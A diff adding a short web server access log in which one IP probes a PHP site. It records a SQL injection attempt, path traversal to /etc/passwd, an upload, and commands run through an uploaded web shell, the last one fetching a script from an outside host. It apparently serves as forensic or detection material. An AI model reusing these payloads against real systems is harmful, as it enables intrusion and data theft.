@@ -1,0 +1,7 @@
+192.168.1.45 - - [14/Nov/2026:08:12:04 +0000] "GET /index.php HTTP/1.1" 200 4521 "-" "Mozilla/5.0"
+185.220.101.42 - - [14/Nov/2026:08:15:11 +0000] "GET /robots.txt HTTP/1.1" 200 128 "-" "python-requests/2.31.0"
+185.220.101.42 - - [14/Nov/2026:08:15:45 +0000] "GET /login.php?user=admin' OR '1'='1 HTTP/1.1" 500 532 "-" "sqlmap/1.7"
+185.220.101.42 - - [14/Nov/2026:08:16:22 +0000] "GET /download.php?file=../../../../etc/passwd HTTP/1.1" 200 1842 "-" "curl/8.4.0"
+185.220.101.42 - - [14/Nov/2026:08:18:05 +0000] "POST /upload.php HTTP/1.1" 200 89 "-" "curl/8.4.0"
+185.220.101.42 - - [14/Nov/2026:08:19:10 +0000] "GET /uploads/shell.php?cmd=id HTTP/1.1" 200 64 "-" "curl/8.4.0"
+185.220.101.42 - - [14/Nov/2026:08:25:00 +0000] "GET /uploads/shell.php?cmd=curl+http://45.133.1.99/beacon.sh HTTP/1.1" 200 112 "-" "curl/8.4.0"
